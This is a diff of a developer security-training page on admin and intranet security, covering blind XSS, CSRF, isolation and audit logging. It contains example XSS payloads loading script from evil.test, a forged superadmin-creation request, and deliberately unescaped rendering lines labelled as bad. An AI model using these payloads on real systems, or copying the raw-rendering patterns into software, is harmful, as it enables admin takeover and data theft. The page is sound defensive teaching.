@@ -36,7 +36,7 @@
 <link rel="apple-touch-icon" href="apple-touch-icon.png">
 <link rel="manifest" href="site.webmanifest">
 <meta name="theme-color" content="#f6f5f1">
-<link rel="stylesheet" href="assets/site.css?v=9e0b4112e4">
+<link rel="stylesheet" href="assets/site.css?v=87ace4bf5b">
 <script src="assets/consent.js?v=037bb4728c"></script>
 </head>
 <body data-slug="18-intranet-and-admin">
@@ -81,41 +81,52 @@
 <a href="22-additional-resources.html" title="Additional Resources">22·resources</a>
 <span class="grp">| questionnaires:</span>
 <a href="q1-developer-survey.html" title="Developer Security Survey">Q1·developer</a>
-<a href="q2-awareness-survey.html" title="Cyber Threat Awareness Survey">Q2·cyber</a></nav></header>
+<a href="q2-awareness-survey.html" title="Cyber Threat Awareness Survey">Q2·cyber</a></nav>
+<div class="topnav"><a class="tn-prev" href="17-dependencies-and-cves.html" title="17 Dependencies and CVEs"><i>◀</i><span>17 Dependencies and CVEs</span></a><a class="tn-next" href="19-misconfiguration-and-errors.html" title="19 Misconfiguration and Error Handling"><span>19 Misconfiguration and Error Handling</span><i>▶</i></a></div>
+
+</header>
   <main>
 <div class="col">
 <p class="prompt">guest@websec ~ % <b>man 18-intranet-and-admin</b></p>
 <h1>18 · Intranet and Admin Security</h1>
-<p class="lede">Admin tools hold the most power, get built fastest, and get reviewed least. Attackers know. Take over one admin and you have every user.</p>
-<div class="tldr">Treat internal admin tools as high-value targets: isolate them on their own subdomain behind VPN + MFA, escape every user-supplied string they display, require step-up re-auth for destructive actions, and audit-log every admin change.</div>
+<p class="lede">Admin tools hold the most power, get built fastest, and get reviewed least — compromising one admin compromises every user.</p>
+<div class="tldr">Isolate admin on its own subdomain behind VPN + MFA, escape every user string, require step-up re-auth for destructive actions, and audit-log every change.</div>
 <h2 class="h-danger">Why admin interfaces are special</h2>
-<p>Admin screens can do everything, and they display stuff the public typed in: tickets, profiles, filenames. Perfect for XSS.</p>
-<p>"Internal" isn't a wall. Staff browsers also read email and browse the web.</p>
-<h2 class="h-danger">18.1 Cross-site scripting in admin tools</h2>
-<p>One unescaped field in an admin page is enough. The script runs as the admin and can quietly create a new admin.</p>
-<div class="anim" data-actors="Attacker|Public site|Admin app|Support agent" data-title="From support ticket to full takeover"><script type="application/json">[{"f": 0, "t": 1, "l": "ticket subject: Refund <script src=//evil.test/a.js>", "k": "a", "c": "The public site escapes it correctly, so nothing happens there."}, {"f": 3, "t": 2, "l": "GET /admin/tickets", "c": "An agent opens the ticket queue in the internal admin tool."}, {"f": 2, "t": 3, "l": "<td><%= raw ticket.subject %><\/td>", "k": "a", "c": "The admin view was built quickly and renders the subject unescaped."}, {"n": 3, "l": "a.js runs with the agent's session", "k": "a", "c": "The script runs on <code>admin.example.com<\/code>. It can read the CSRF token from the page, so tokens don't help."}, {"f": 3, "t": 2, "l": "POST /admin/users {role: superadmin, email: backup@evil.test}", "k": "a", "c": "It creates a new superadmin silently."}, {"f": 0, "t": 2, "l": "log in as backup@evil.test → export all customers", "k": "a", "c": "<b>Full compromise.<\/b> The audit log blames the agent."}, {"n": 2, "l": "escaped views + CSP + re-auth for role changes + alert on new admins", "k": "k", "c": "Any one of these breaks the chain. Escaping is the real fix; the rest limit the damage."}]</script></div>
-<p>Same fixes as section 04, applied <b>just as strictly</b> to internal tools.</p>
-<h2 class="h-danger">18.2 Cross-site request forgery against admins</h2>
-<p>CSRF against an admin can do anything the admin can. Real example: a web page that silently changed people's home router settings.</p>
-<p>Same defenses as section 07. Never turn CSRF off "because it's internal".</p>
-<h2 class="h-fix">18.3 Additional precautions</h2>
-<p>Plan for the day an admin account gets taken:</p>
+<p>Admin screens render untrusted public data (tickets, profiles, filenames) with full privileges. "Internal" isn't a wall — staff browsers also read email and browse the web.</p>
+<div class="ig ig-flow">
+<div class="ig-s c"><span class="ig-i">🛡️</span><b>VPN / IP Gate</b><small>office or VPN range only</small></div>
+<div class="ig-s p"><span class="ig-i">🌐</span><b>Own Subdomain</b><small>admin.example.com</small></div>
+<div class="ig-s g"><span class="ig-i">🔑</span><b>Admin + MFA</b><small>passkey / security key</small></div>
+<div class="ig-s y"><span class="ig-i">⏱️</span><b>Role + Re-auth</b><small>confirm risky actions</small></div>
+<div class="ig-s g"><span class="ig-i">📜</span><b>Audit + Alert</b><small>log every change</small></div>
+</div>
+<h2 class="h-danger">18.1 XSS &amp; 18.2 CSRF in admin tools</h2>
+<p>One unescaped field (blind XSS) or disabled CSRF check lets an attacker act as an admin and silently create a new superadmin.</p>
+<div class="anim" data-actors="Attacker|Public site|Admin app|Support agent" data-title="From support ticket to full takeover"><script type="application/json">[{"f": 0, "t": 1, "l": "ticket subject: Refund <script src=//evil.test/a.js>", "k": "a", "c": "Public site escapes it; nothing happens there."}, {"f": 3, "t": 2, "l": "GET /admin/tickets", "c": "Agent opens the ticket queue in admin."}, {"f": 2, "t": 3, "l": "<td><%= raw ticket.subject %><\/td>", "k": "a", "c": "Admin view renders subject unescaped."}, {"n": 3, "l": "a.js runs with agent's session", "k": "a", "c": "Runs on <code>admin.example.com<\/code>; reads CSRF token."}, {"f": 3, "t": 2, "l": "POST /admin/users {role: superadmin, email: backup@evil.test}", "k": "a", "c": "Silently creates a new superadmin."}, {"f": 0, "t": 2, "l": "log in as backup@evil.test → export all customers", "k": "a", "c": "<b>Full compromise.<\/b> Audit log blames the agent."}, {"n": 2, "l": "escaped views + CSP + re-auth + new-admin alert", "k": "k", "c": "Escaping breaks the chain; the rest limit blast radius."}]</script></div>
+<div class="code" data-label="Escape output &amp; keep CSRF on in admin">
+<pre data-lang="rails"><span class="ok">&lt;td&gt;&lt;%= ticket.subject %&gt;&lt;/td&gt;</span>                     <span class="c"># auto-escaped</span>
+<span class="bad">&lt;td&gt;&lt;%= raw ticket.subject %&gt;&lt;/td&gt;</span>                 <span class="c"># blind XSS in admin</span>
+
+class Admin::BaseController &lt; ApplicationController
+  <span class="bad"># NEVER: skip_forgery_protection</span>
+end</pre>
+<pre data-lang="node"><span class="ok">&lt;td&gt;&lt;%= ticket.subject %&gt;&lt;/td&gt;</span>                     <span class="c">// EJS: escaped</span>
+<span class="bad">&lt;td&gt;&lt;%- ticket.subject %&gt;&lt;/td&gt;</span>                     <span class="c">// EJS: raw HTML (blind XSS)</span></pre>
+</div>
+<h2 class="h-fix">18.3 Defense in depth for admin</h2>
+<p>Assume an admin session will eventually be stolen — limit the blast radius:</p>
 <div class="demo"><header><b>sim: admin hardening</b><span>an attacker gets an agent's session; how far can they go?</span></header><div class="body">
 <div class="grid2">
 <div id="ad-opts" style="display:grid;gap:6px"></div>
 <div><p class="cap">blast radius</p><div class="meter"><span id="ad-bar"></span></div><div class="out" id="ad-out" style="margin-top:10px"></div></div>
 </div>
 </div></div>
-<ul>
-<li><b>Roles.</b> Support doesn't need finance powers. Check on the server, every time.</li>
-<li><b>Separate admin logins</b> with passkeys or security keys.</li>
-<li><b>Ask again</b> before dangerous actions like exports or role changes.</li>
-<li><b>VPN or office network only.</b></li>
-<li><b>Own subdomain</b>, like <code>admin.example.com</code>, so public-site XSS can't reach admin cookies.</li>
-<li><b>Audit log + alerts</b> on every privileged action.</li>
-</ul>
-<div class="rp no">Nothing built in. Admin gems escape output, but roles, IP limits, re-auth and audit logs are ours (try <code>pundit</code> and <code>audited</code>).</div>
-<div class="code">
+<div class="ig ig-vs">
+<div class="bad"><b>✗ Don't</b><ul><li>Mount admin at <code>example.com/admin</code></li><li>Share cookies or logins with public users</li><li>Disable CSRF "because it's internal"</li><li>Give every staff member superadmin</li></ul></div>
+<div class="ok"><b>✓ Do</b><ul><li>Isolate on <code>admin.example.com</code> (host-only cookie)</li><li>Require VPN + separate admin login + passkey/MFA</li><li>Enforce server-side roles + 5-min re-auth</li><li>Audit-log &amp; alert on role/export changes</li></ul></div>
+</div>
+<div class="rp no">Admin gems escape output, but roles, IP limits, re-auth, and audit logs are on you (try <code>pundit</code> + <code>audited</code>).</div>
+<div class="code" data-label="Layered admin lockdown (Rails / Express)">
 <pre data-lang="rails"><span class="c"># config/routes.rb: admin only on its own host</span>
 constraints(host: "admin.example.com") do
   namespace :admin do
@@ -131,7 +142,7 @@ class Admin::BaseController &lt; ApplicationController
 end
 
 class Admin::RolesController &lt; Admin::BaseController
-  before_action -&gt; { require_recent_auth!(5.minutes) }   <span class="c"># your helper: re-prompt</span>
+  before_action -&gt; { require_recent_auth!(5.minutes) } <span class="c"># step-up re-auth</span>
   def update
     user = User.find(params[:user_id])
     authorize user, :change_role?                  <span class="c"># Pundit policy</span>
@@ -141,8 +152,8 @@ class Admin::RolesController &lt; Admin::BaseController
 end</pre>
 <pre data-lang="node"><span class="c">// Express: lock the admin router down in layers</span>
 const admin = express.Router();
-admin.use(requireNetwork(["10.0.0.0/8"]));          <span class="c">// VPN range (behind a trusted proxy)</span>
-admin.use(requireAdminSession);                       <span class="c">// separate admin login + MFA</span>
+admin.use(requireNetwork(["10.0.0.0/8"]));          <span class="c">// VPN range (behind trusted proxy)</span>
+admin.use(requireAdminSession);                     <span class="c">// separate admin login + MFA</span>
 admin.use(helmet.contentSecurityPolicy({ directives: { defaultSrc: ["'self'"] } }));
 
 admin.post("/users/:id/role", requireRole("superadmin"), requireRecentAuth(5 * 60),
@@ -150,8 +161,9 @@ admin.post("/users/:id/role", requireRole("superadmin"), requireRecentAuth(5 * 6
     await audit.log(req.admin.id, "role_change", req.params.id, req.body.role);
     …
   });
-app.use(vhost("admin.example.com", admin));            <span class="c">// separate host</span></pre>
+app.use(vhost("admin.example.com", admin));         <span class="c">// separate host</span></pre>
 </div>
+<div class="term" data-title="Verify admin isolation from outside VPN" data-prompt="~ %"><script type="application/json">[{"c":"curl -i https://admin.example.com/admin/users","o":"HTTP/2 403 Forbidden","n":"Blocked at VPN/IP layer before reaching login"},{"c":"curl -i https://example.com/admin/users","o":"HTTP/2 404 Not Found","n":"Host constraint prevents admin routes on public domain"}]</script></div>
 
 <h2 class="h-try" id="check">Check yourself</h2>
 <div class="quiz" data-a="2"><p>A customer submits <code>&lt;script src="https://evil.test/x.js"&gt;&lt;/script&gt;</code> as their company name. The public app escapes it, so nothing happens there. How can it still compromise you?</p><div class="opts"><button type="button">It runs inside PostgreSQL backups</button><button type="button">It breaks TLS certificates</button><button type="button">An internal admin dashboard renders <code>&lt;%= raw company.name %&gt;</code> and the payload executes inside a logged-in admin's browser (blind XSS)</button><button type="button">It bypasses VPN firewalls directly</button></div><p class="explain">Internal tools view untrusted public data with the highest privileges — escape output and enforce CSP on admin apps just as strictly.</p></div>
@@ -162,7 +174,7 @@ app.use(vhost("admin.example.com", admin));            <span class="c">// separa
   </main>
   <footer class="site">Based on the <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), the <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, the <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> and <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla's Web Security Guidelines</a>. Written for our dev team; code samples are illustrative.</footer>
 </div>
-<script src="assets/site.js?v=3679aafbd8"></script>
+<script src="assets/site.js?v=c2576142b5"></script>
 <script src="assets/pages/18-intranet-and-admin.js?v=6ed6f56b7a"></script>
 </body>
 </html>
